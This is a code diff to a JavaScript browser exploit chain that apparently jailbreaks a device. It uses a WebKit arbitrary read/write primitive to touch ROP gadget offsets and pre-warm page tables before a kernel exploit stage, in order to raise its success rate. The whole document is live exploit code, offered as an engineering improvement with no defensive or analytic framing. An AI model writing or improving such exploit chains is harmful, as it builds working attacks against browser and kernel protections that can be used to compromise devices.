@@ -12,7 +12,7 @@
   const HISTORY_KEY = 'wobkot.fast.history';
   const ATTEMPT_KEY = 'wobkot.fast.kernelAttempted';
   const ALREADY_KEY = 'wobkot.fast.alreadyJailbroken';
-  const BUILD = '26';
+  const BUILD = '27';
 
   const state = {
     busy: false,
@@ -168,6 +168,35 @@
       logger.debug(`[phase] ${name} ${state.phases[name].toFixed(1)} s`);
     } catch (err) {
       // logging must never break the run
+    }
+  }
+
+  // Upstream wobkot success-rate fix (e41d004), adapted: before the kernel
+  // stage runs, touch every WebKit gadget the engine will ROP against through
+  // the userland ARW so the kernel context's page tables are already warm.
+  function prewarm_afterglow_gadgets() {
+    try {
+      const off = globalThis.AfterglowOffsets;
+      if (!off || typeof off.offsetsFor !== 'function') return;
+      const entry = off.offsetsFor(navigator.userAgent);
+      if (!entry) return;
+      let count = 0;
+      for (const key in entry) {
+        if (!key.startsWith('wk_') || typeof entry[key] !== 'number') continue;
+        try {
+          arw.view(webkit_base.add(entry[key])).getBInt(0, true);
+          count += 1;
+        } catch (err) {
+          // a bad touch must never break the run
+        }
+      }
+      try {
+        logger.debug(`[prewarm] touched ${count} webkit gadgets`);
+      } catch (err) {
+        // ignore
+      }
+    } catch (err) {
+      // the prewarm is an optimisation, never a failure
     }
   }
 
@@ -583,7 +612,6 @@
         fw: version.key,
         params: buildParams(),
       });
-
       // Surface Afterglow's main phases while its detailed log stays hidden.
       const afterglow_mark = state.ctx.mark;
       state.ctx.mark = function (tag, detail) {
@@ -602,6 +630,7 @@
       };
 
       markPhase('module');
+      prewarm_afterglow_gadgets();
 
       if (query().get('probe') === '1') {
         const probe = Afterglow.probeAfterglow(state.ctx);
